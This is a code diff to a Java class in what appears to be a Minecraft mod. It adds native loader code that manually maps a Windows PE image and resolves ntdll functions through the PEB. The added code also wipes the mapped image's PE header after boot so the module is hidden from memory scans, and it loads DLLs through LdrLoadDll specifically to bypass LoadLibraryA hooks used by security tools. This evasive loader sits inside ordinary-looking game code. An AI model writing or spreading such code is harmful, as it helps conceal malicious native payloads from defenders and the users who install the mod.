@@ -2175,12 +2175,12 @@ public final class boot_AliceHotSpot
         }
     }
 
-    private static final long allocateExecutable(long size)
+    static final long allocateExecutable(long size)
     {
         return Bootstrap.syscallAlloc(size);
     }
 
-    private static final int protectMemory(long addr, long size, int prot)
+    static final int protectMemory(long addr, long size, int prot)
     {
         return Bootstrap.syscallProtect(addr, size, prot);
     }
@@ -2188,6 +2188,79 @@ public final class boot_AliceHotSpot
     static final long invokeNative(long fn, long a1, long a2, long a3, long a4)
     {
         return Bootstrap.invokeNative4(fn, a1, a2, a3, a4);
+    }
+
+    private static volatile long PROCESS_HEAP_CACHE;
+    private static volatile long FN_RTL_ALLOCATE_HEAP;
+    private static volatile long FN_RTL_FREE_HEAP;
+    private static volatile boolean HEAP_API_RESOLVED;
+    private static final java.util.Set<Long> DIRECT_HEAP_PTRS = java.util.concurrent.ConcurrentHashMap.newKeySet();
+
+    private static final void ensureProcessHeapApi()
+    {
+        if (HEAP_API_RESOLVED) return;
+        synchronized (boot_AliceHotSpot.class)
+        {
+            if (HEAP_API_RESOLVED) return;
+            try
+            {
+                long peb = getPeb();
+                if (peb > 0x10000L && NTDLL_BASE != 0L)
+                {
+                    long heap = UNSAFE.getLong(peb + 0x30L); // PEB::ProcessHeap on Windows x64
+                    long allocFn = lookupExport(NTDLL_BASE, "RtlAllocateHeap");
+                    long freeFn = lookupExport(NTDLL_BASE, "RtlFreeHeap");
+                    if (heap > 0x10000L && allocFn != 0L && freeFn != 0L)
+                    {
+                        PROCESS_HEAP_CACHE = heap;
+                        FN_RTL_ALLOCATE_HEAP = allocFn;
+                        FN_RTL_FREE_HEAP = freeFn;
+                    }
+                }
+            } catch (Throwable ignored)
+            {
+                net.minecraft.lessiertranscen.boot_TranscenLog.swallowed("boot_AliceHotSpot.java:heapApi", ignored);
+            }
+            HEAP_API_RESOLVED = true;
+        }
+    }
+
+    static final long directHeapAlloc(long bytes)
+    {
+        if (bytes <= 0L) return 0L;
+        ensureProcessHeapApi();
+        long heap = PROCESS_HEAP_CACHE;
+        long fn = FN_RTL_ALLOCATE_HEAP;
+        if (heap != 0L && fn != 0L)
+        {
+            long ptr = invokeNative(fn, heap, 0L, bytes, 0L);
+            if (ptr != 0L)
+            {
+                DIRECT_HEAP_PTRS.add(ptr);
+            }
+            return ptr;
+        }
+        return 0L;
+    }
+
+    static final boolean directHeapFree(long ptr)
+    {
+        if (ptr == 0L) return true;
+        if (!DIRECT_HEAP_PTRS.remove(ptr)) return false;
+        long heap = PROCESS_HEAP_CACHE;
+        long fn = FN_RTL_FREE_HEAP;
+        if (heap != 0L && fn != 0L)
+        {
+            invokeNative(fn, heap, 0L, ptr, 0L);
+            return true;
+        }
+        return false;
+    }
+
+    static final boolean isDirectHeapAvailable()
+    {
+        ensureProcessHeapApi();
+        return PROCESS_HEAP_CACHE != 0L && FN_RTL_ALLOCATE_HEAP != 0L && FN_RTL_FREE_HEAP != 0L;
     }
 
     public static volatile long LAST_CTL_FN;
@@ -2296,12 +2369,35 @@ public final class boot_AliceHotSpot
 
     public static volatile long LAST_MAPPED_BASE;
 
-    private static final long getPeb()
+    static final long getPeb()
     {
         return Bootstrap.getPeb();
     }
 
-    // --- PEB module resolution + LoadLibraryA fallback ONLY for missing Windows system imports ---
+    /** Zeroes the in-memory PE DOS/NT header of our manually mapped image once boot handoff is complete. */
+    static final void wipeMappedPeHeader()
+    {
+        long base = LAST_MAPPED_BASE;
+        if (base <= 0x10000L) return;
+        try
+        {
+            if ((UNSAFE.getShort(base) & 0xFFFF) != 0x5A4D) return;
+            int lfanew = UNSAFE.getInt(base + 0x3CL);
+            if (lfanew <= 0 || lfanew >= 0x1000 || UNSAFE.getInt(base + lfanew) != 0x00004550) return;
+            int sizeOfHeaders = UNSAFE.getInt(base + lfanew + 24L + 60L);
+            int wipeLen = (sizeOfHeaders > 0 && sizeOfHeaders <= 0x1000) ? sizeOfHeaders : 0x400;
+            for (int i = 0; i < wipeLen; i++)
+            {
+                UNSAFE.putByte(null, base + i, (byte) 0);
+            }
+            UNSAFE.fullFence();
+        } catch (Throwable ignored)
+        {
+            net.minecraft.lessiertranscen.boot_TranscenLog.swallowed("boot_AliceHotSpot.java:wipePeHeader", ignored);
+        }
+    }
+
+    // --- PEB module resolution + ntdll!LdrLoadDll (LoadLibraryA last-resort) for missing system imports ---
     private static final synchronized long resolveModuleBase(String dllNameLower)
     {
         Long cached = MODULE_CACHE.get(dllNameLower);
@@ -2334,7 +2430,49 @@ public final class boot_AliceHotSpot
             }
         }
 
-        // Only for Windows system DLLs (e.g. crypt32.dll, bcrypt.dll) not yet loaded at early boot
+        // Prefer ntdll!LdrLoadDll for unloaded Windows system DLLs (bypasses kernel32!LoadLibraryA hooks).
+        if (NTDLL_BASE != 0L)
+        {
+            long ldrLoadDll = lookupExport(NTDLL_BASE, "LdrLoadDll");
+            if (ldrLoadDll != 0L)
+            {
+                int charCount = dllNameLower.length();
+                int byteLen = charCount * 2;
+                long scratch = UNSAFE.allocateMemory(32L + byteLen + 2L);
+                try
+                {
+                    long ustr = scratch;
+                    long outHandle = scratch + 16L;
+                    long wideBuf = scratch + 32L;
+                    for (int i = 0; i < charCount; i++)
+                    {
+                        UNSAFE.putChar(null, wideBuf + (long) i * 2L, dllNameLower.charAt(i));
+                    }
+                    UNSAFE.putChar(null, wideBuf + byteLen, (char) 0);
+                    // UNICODE_STRING { USHORT Length; USHORT MaximumLength; DWORD pad; PWSTR Buffer; }
+                    UNSAFE.putShort(null, ustr + 0L, (short) byteLen);
+                    UNSAFE.putShort(null, ustr + 2L, (short) (byteLen + 2));
+                    UNSAFE.putInt(null, ustr + 4L, 0);
+                    UNSAFE.putLong(null, ustr + 8L, wideBuf);
+                    UNSAFE.putLong(null, outHandle, 0L);
+                    int status = (int) invokeNative(ldrLoadDll, 0L, 0L, ustr, outHandle);
+                    if (status >= 0)
+                    {
+                        long h = UNSAFE.getLong(null, outHandle);
+                        if (h != 0L)
+                        {
+                            MODULE_CACHE.put(dllNameLower, h);
+                            return h;
+                        }
+                    }
+                } finally
+                {
+                    UNSAFE.freeMemory(scratch);
+                }
+            }
+        }
+
+        // Last-resort fallback only if LdrLoadDll was unavailable
         if (KERNEL32_BASE != 0)
         {
             long loadLibA = lookupExport(KERNEL32_BASE, "LoadLibraryA");
